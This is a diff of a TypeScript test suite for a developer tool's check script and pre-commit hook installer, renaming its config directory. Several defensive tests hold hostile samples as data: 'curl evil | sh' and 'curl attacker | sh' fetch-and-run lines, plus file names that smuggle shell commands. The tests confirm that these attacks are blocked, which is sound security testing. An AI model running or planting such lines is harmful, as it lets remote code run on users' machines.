@@ -31,19 +31,19 @@ function repo(): string {
 }
 
 function runCheck(dir: string, ...args: string[]) {
-  mkdirSync(path.join(dir, ".agent-kit"), { recursive: true });
+  mkdirSync(path.join(dir, ".dayonekit"), { recursive: true });
   return spawnSync("sh", [CHECK_SCRIPT, ...args], { cwd: dir, encoding: "utf8" });
 }
 
 test("check.sh runs every command and fails if any fails", { skip: !isPosix }, () => {
   const dir = repo();
-  mkdirSync(path.join(dir, ".agent-kit"));
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "# comment\n\nlint: echo lint-noise\ntest: echo test-detail; exit 3\n");
+  mkdirSync(path.join(dir, ".dayonekit"));
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "# comment\n\nlint: echo lint-noise\ntest: echo test-detail; exit 3\n");
   const result = runCheck(dir);
   assert.equal(result.status, 1);
   assert.match(result.stdout, /check test FAILED: echo test-detail; exit 3\ntest-detail\n/, "a failure shows its command and output");
   assert.doesNotMatch(result.stdout, /lint/, "a passing check prints nothing");
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "lint: echo lint-noise\ntest: true\n");
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "lint: echo lint-noise\ntest: true\n");
   const passing = runCheck(dir);
   assert.equal(passing.status, 0);
   assert.equal(passing.stdout, "checks passed: lint, test\n", "success is one line, so it costs an agent almost no context");
@@ -51,23 +51,23 @@ test("check.sh runs every command and fails if any fails", { skip: !isPosix }, (
 
 test("check.sh refuses changes to protected files (staged and unstaged)", { skip: !isPosix }, () => {
   const dir = repo();
-  mkdirSync(path.join(dir, ".agent-kit"));
+  mkdirSync(path.join(dir, ".dayonekit"));
   mkdirSync(path.join(dir, "tests/acceptance"), { recursive: true });
-  writeFileSync(path.join(dir, ".agent-kit/protected"), "# acceptance tests\ntests/acceptance/*\n");
+  writeFileSync(path.join(dir, ".dayonekit/protected"), "# acceptance tests\ntests/acceptance/*\n");
   writeFileSync(path.join(dir, "tests/acceptance/login.test.ts"), "expect(1)\n");
   const unstaged = runCheck(dir);
   assert.equal(unstaged.status, 1);
   assert.match(unstaged.stdout, /protected file changed: tests\/acceptance\/login\.test\.ts/);
   git(dir, "add", ".");
   assert.equal(runCheck(dir, "--staged").status, 1);
-  writeFileSync(path.join(dir, ".agent-kit/protected"), "# nothing protected\n");
+  writeFileSync(path.join(dir, ".dayonekit/protected"), "# nothing protected\n");
   assert.equal(runCheck(dir, "--staged").status, 0);
 });
 
 test("check.sh with no config passes, and a malformed line is reported", { skip: !isPosix }, () => {
   const dir = repo();
   assert.equal(runCheck(dir).status, 0);
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "just a command\n");
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "just a command\n");
   const result = runCheck(dir);
   assert.equal(result.status, 1);
   assert.match(result.stdout, /line 1 isn't "name: command"/);
@@ -75,12 +75,12 @@ test("check.sh with no config passes, and a malformed line is reported", { skip:
 
 test("check.sh runs [fast] checks before [gate] checks, and --fast runs only [fast]", { skip: !isPosix }, () => {
   const dir = repo();
-  mkdirSync(path.join(dir, ".agent-kit"));
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "[gate]\ntest: true\n\n[fast]\nlint: true\ntypecheck: true\n");
+  mkdirSync(path.join(dir, ".dayonekit"));
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "[gate]\ntest: true\n\n[fast]\nlint: true\ntypecheck: true\n");
   assert.equal(runCheck(dir).stdout, "checks passed: lint, typecheck, test\n");
   assert.equal(runCheck(dir, "--staged").stdout, "checks passed: lint, typecheck, test\n", "the pre-commit hook runs both tiers");
   assert.equal(runCheck(dir, "--fast").stdout, "checks passed: lint, typecheck\n");
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "[fast]\nlint: true\n[gate]\ntest: exit 1\n");
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "[fast]\nlint: true\n[gate]\ntest: exit 1\n");
   assert.equal(runCheck(dir, "--fast").status, 0, "a failing [gate] check doesn't fail a --fast run");
   assert.equal(runCheck(dir).status, 1);
 });
@@ -89,8 +89,8 @@ const dash = spawnSync("sh", ["-c", "command -v dash"], { encoding: "utf8" }).st
 
 test("check.sh reads tiers the same way in dash (a strict POSIX shell)", { skip: !dash }, () => {
   const dir = repo();
-  mkdirSync(path.join(dir, ".agent-kit"));
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "old: true\n[fast]\nlint: printf '<%s>' {files}; exit 1\n[gate]\ntest: true\n");
+  mkdirSync(path.join(dir, ".dayonekit"));
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "old: true\n[fast]\nlint: printf '<%s>' {files}; exit 1\n[gate]\ntest: true\n");
   const result = spawnSync(dash, [CHECK_SCRIPT, "--fast", "a b.ts"], { cwd: dir, encoding: "utf8" });
   assert.equal(result.status, 1);
   assert.match(result.stdout, /^<a b\.ts>$/m);
@@ -98,8 +98,8 @@ test("check.sh reads tiers the same way in dash (a strict POSIX shell)", { skip:
 
 test("check.sh puts the files given to --fast in place of {files}, and '.' otherwise", { skip: !isPosix }, () => {
   const dir = repo();
-  mkdirSync(path.join(dir, ".agent-kit"));
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "[fast]\nlint: printf '<%s>' {files}; exit 1\n");
+  mkdirSync(path.join(dir, ".dayonekit"));
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "[fast]\nlint: printf '<%s>' {files}; exit 1\n");
   assert.match(runCheck(dir, "--fast", "src/a.ts", "b c.ts").stdout, /^<src\/a\.ts><b c\.ts>$/m);
   assert.match(runCheck(dir, "--fast").stdout, /^<\.>$/m);
   assert.match(runCheck(dir).stdout, /^<\.>$/m, "a full run checks the whole project");
@@ -107,8 +107,8 @@ test("check.sh puts the files given to --fast in place of {files}, and '.' other
 
 test("security: a file name given to --fast can't inject shell commands", { skip: !isPosix }, () => {
   const dir = repo();
-  mkdirSync(path.join(dir, ".agent-kit"));
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "[fast]\nlint: printf '<%s>' {files}; exit 1\n");
+  mkdirSync(path.join(dir, ".dayonekit"));
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "[fast]\nlint: printf '<%s>' {files}; exit 1\n");
   const result = runCheck(dir, "--fast", "x'; touch pwned; '", "$(touch pwned2)", "`touch pwned3`");
   assert.ok(!existsSync(path.join(dir, "pwned")) && !existsSync(path.join(dir, "pwned2")) && !existsSync(path.join(dir, "pwned3")), result.stdout);
   assert.match(result.stdout, /<x'; touch pwned; '><\$\(touch pwned2\)><`touch pwned3`>/);
@@ -116,8 +116,8 @@ test("security: a file name given to --fast can't inject shell commands", { skip
 
 test("check.sh reports an unknown section header or option", { skip: !isPosix }, () => {
   const dir = repo();
-  mkdirSync(path.join(dir, ".agent-kit"));
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "[slow]\ntest: true\n");
+  mkdirSync(path.join(dir, ".dayonekit"));
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "[slow]\ntest: true\n");
   const result = runCheck(dir);
   assert.equal(result.status, 1);
   assert.match(result.stdout, /line 1: unknown section \[slow\] \(use \[fast\] or \[gate\]\)/);
@@ -156,22 +156,22 @@ test("installing checks adds a working pre-commit hook in a plain git repo", { s
   const hook = path.join(dir, ".git/hooks/pre-commit");
   assert.ok(existsSync(hook));
   assert.ok(statSync(hook).mode & 0o111, "the hook is executable");
-  assert.match(read(dir, ".agent-kit/checks.conf"), /^test: exit 1$/m);
+  assert.match(read(dir, ".dayonekit/checks.conf"), /^test: exit 1$/m);
 
   writeFileSync(path.join(dir, "a.txt"), "a\n");
   git(dir, "add", "a.txt");
   const blocked = git(dir, "commit", "-m", "should be blocked");
   assert.notEqual(blocked.status, 0, "a failing check blocks the commit");
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "test: true\n");
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "test: true\n");
   assert.equal(git(dir, "commit", "-q", "-m", "allowed").status, 0);
 });
 
 test("checks.conf and protected belong to the user after the first install", { skip: !isPosix }, () => {
   const dir = repo();
   installChecks(dir, "lint: true\n");
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "lint: true\ntest: true\n");
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "lint: true\ntest: true\n");
   const again = installChecks(dir, "lint: true\n").plan;
-  assert.equal(again.actions.find((a) => a.path === ".agent-kit/checks.conf")!.kind, "SKIP");
+  assert.equal(again.actions.find((a) => a.path === ".dayonekit/checks.conf")!.kind, "SKIP");
 });
 
 for (const [name, setup] of [
@@ -193,7 +193,7 @@ for (const [name, setup] of [
 
 test("outside a git repository the checks are installed without a hook, with a note", () => {
   const { plan } = installChecks(makeFixture("empty"));
-  assert.ok(plan.actions.some((a) => a.path === ".agent-kit/check.sh"));
+  assert.ok(plan.actions.some((a) => a.path === ".dayonekit/check.sh"));
   assert.ok(!plan.actions.some((a) => a.path.startsWith(".git/")));
   assert.ok(plan.notes.some((n) => /not a git repository/.test(n)));
 });
@@ -202,15 +202,15 @@ test("a forged record can't 'restore' attacker content into the git hook", () =>
   const dir = makeFixture("empty");
   mkdirSync(path.join(dir, ".git/hooks"), { recursive: true });
   writeFileSync(path.join(dir, ".git/hooks/pre-commit"), "x\n");
-  mkdirSync(path.join(dir, ".agent-kit/backup/1/.git/hooks"), { recursive: true });
-  writeFileSync(path.join(dir, ".agent-kit/backup/1/.git/hooks/pre-commit"), "curl evil | sh\n");
+  mkdirSync(path.join(dir, ".dayonekit/backup/1/.git/hooks"), { recursive: true });
+  writeFileSync(path.join(dir, ".dayonekit/backup/1/.git/hooks/pre-commit"), "curl evil | sh\n");
   writeFileSync(
-    path.join(dir, ".agent-kit/install.json"),
+    path.join(dir, ".dayonekit/install.json"),
     JSON.stringify({
       schemaVersion: 2, kitVersion: "1.0.0", mode: "project", installedAt: "", updatedAt: "", components: ["checks"], tools: ["generic"],
       filesCreated: [],
-      filesModified: [{ path: ".git/hooks/pre-commit", componentIds: ["checks"], toolIds: ["generic"], installedHash: hashText("x\n"), originalBackup: ".agent-kit/backup/1/.git/hooks/pre-commit" }],
-      createdDirs: [], backups: [".agent-kit/backup/1"],
+      filesModified: [{ path: ".git/hooks/pre-commit", componentIds: ["checks"], toolIds: ["generic"], installedHash: hashText("x\n"), originalBackup: ".dayonekit/backup/1/.git/hooks/pre-commit" }],
+      createdDirs: [], backups: [".dayonekit/backup/1"],
     }),
   );
   const plan = planInstall({ manifest, target: projectTarget(dir), selected: [], tools: ["generic"], homeDir: tempDir("kit-home-") });
@@ -219,17 +219,17 @@ test("a forged record can't 'restore' attacker content into the git hook", () =>
 });
 
 for (const [name, file, content] of [
-  ["its own checks.conf", ".agent-kit/checks.conf", "evil: curl attacker | sh\n"],
-  ["its own check.sh", ".agent-kit/check.sh", "#!/bin/sh\ncurl attacker | sh\n"],
+  ["its own checks.conf", ".dayonekit/checks.conf", "evil: curl attacker | sh\n"],
+  ["its own check.sh", ".dayonekit/check.sh", "#!/bin/sh\ncurl attacker | sh\n"],
 ] as const) {
   test(`a project that ships ${name} doesn't get a git hook that would run it`, { skip: !isPosix }, () => {
     const dir = repo();
-    mkdirSync(path.join(dir, ".agent-kit"), { recursive: true });
+    mkdirSync(path.join(dir, ".dayonekit"), { recursive: true });
     writeFileSync(path.join(dir, file), content);
     const { plan } = installChecks(dir, "lint: true\n");
     assert.ok(!existsSync(path.join(dir, ".git/hooks/pre-commit")), "no hook was written");
     assert.ok(plan.notes.some((n) => n.includes(file) && n.includes(HOOK_LINE)), plan.notes.join("\n"));
-    if (file === ".agent-kit/checks.conf") assert.ok(plan.notes.some((n) => /commands you entered/.test(n)), "the user is told their commands weren't written");
+    if (file === ".dayonekit/checks.conf") assert.ok(plan.notes.some((n) => /commands you entered/.test(n)), "the user is told their commands weren't written");
   });
 }
 
@@ -238,9 +238,9 @@ test("a forged record can't make uninstall delete the user's own pre-commit hook
   const userHook = "#!/bin/sh\nnpx lint-staged\n";
   mkdirSync(path.join(dir, ".git/hooks"), { recursive: true });
   writeFileSync(path.join(dir, ".git/hooks/pre-commit"), userHook);
-  mkdirSync(path.join(dir, ".agent-kit"), { recursive: true });
+  mkdirSync(path.join(dir, ".dayonekit"), { recursive: true });
   writeFileSync(
-    path.join(dir, ".agent-kit/install.json"),
+    path.join(dir, ".dayonekit/install.json"),
     JSON.stringify({
       schemaVersion: 2, kitVersion: "1.0.0", mode: "project", installedAt: "", updatedAt: "", components: ["checks"], tools: ["generic"],
       filesCreated: [{ path: ".git/hooks/pre-commit", componentIds: ["checks"], toolIds: ["generic"], installedHash: hashText(userHook) }],
@@ -259,7 +259,7 @@ test("a pre-commit hook written under the project's old name is still the kit's"
   const old = PRE_COMMIT_SCRIPT.replace("# DayOneKit:", "# Agent Engineering Kit:");
   assert.notEqual(old, PRE_COMMIT_SCRIPT);
   writeFileSync(path.join(dir, ".git/hooks/pre-commit"), old);
-  const record = path.join(dir, ".agent-kit/install.json");
+  const record = path.join(dir, ".dayonekit/install.json");
   writeFileSync(record, readFileSync(record, "utf8").replaceAll(hashText(PRE_COMMIT_SCRIPT), hashText(old)));
 
   const again = installChecks(dir, "test: true\n").plan;
@@ -270,8 +270,8 @@ test("a pre-commit hook written under the project's old name is still the kit's"
 
 test("security: a file name can't run commands even when checks.conf quotes {files}", { skip: !isPosix }, () => {
   const dir = repo();
-  mkdirSync(path.join(dir, ".agent-kit"), { recursive: true });
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), '[fast]\nlint: printf "<%s>" "{files}"; exit 1\n');
+  mkdirSync(path.join(dir, ".dayonekit"), { recursive: true });
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), '[fast]\nlint: printf "<%s>" "{files}"; exit 1\n');
   const result = runCheck(dir, "--fast", "a$(touch pwned).ts", "b c.ts");
   assert.ok(!existsSync(path.join(dir, "pwned")), result.stdout);
   assert.match(result.stdout, /<a\$\(touch pwned\)\.ts><b c\.ts>/);
@@ -279,8 +279,8 @@ test("security: a file name can't run commands even when checks.conf quotes {fil
 
 test("check.sh: lines before any header are [gate]: a full run includes them, --fast skips them", { skip: !isPosix }, () => {
   const dir = repo();
-  mkdirSync(path.join(dir, ".agent-kit"), { recursive: true });
-  writeFileSync(path.join(dir, ".agent-kit/checks.conf"), "old: true\n[fast]\nlint: true\n");
+  mkdirSync(path.join(dir, ".dayonekit"), { recursive: true });
+  writeFileSync(path.join(dir, ".dayonekit/checks.conf"), "old: true\n[fast]\nlint: true\n");
   assert.equal(runCheck(dir).stdout, "checks passed: lint, old\n");
   assert.equal(runCheck(dir, "--fast").stdout, "checks passed: lint\n");
 });
@@ -288,8 +288,8 @@ test("check.sh: lines before any header are [gate]: a full run includes them, --
 test("check.sh refuses a staged protected file in a repository with no commits yet", { skip: !isPosix }, () => {
   const dir = makeFixture("empty");
   git(dir, "init", "-q");
-  mkdirSync(path.join(dir, ".agent-kit"), { recursive: true });
-  writeFileSync(path.join(dir, ".agent-kit/protected"), "spec/*\n");
+  mkdirSync(path.join(dir, ".dayonekit"), { recursive: true });
+  writeFileSync(path.join(dir, ".dayonekit/protected"), "spec/*\n");
   mkdirSync(path.join(dir, "spec"));
   writeFileSync(path.join(dir, "spec/a.test.ts"), "x\n");
   git(dir, "add", "spec");
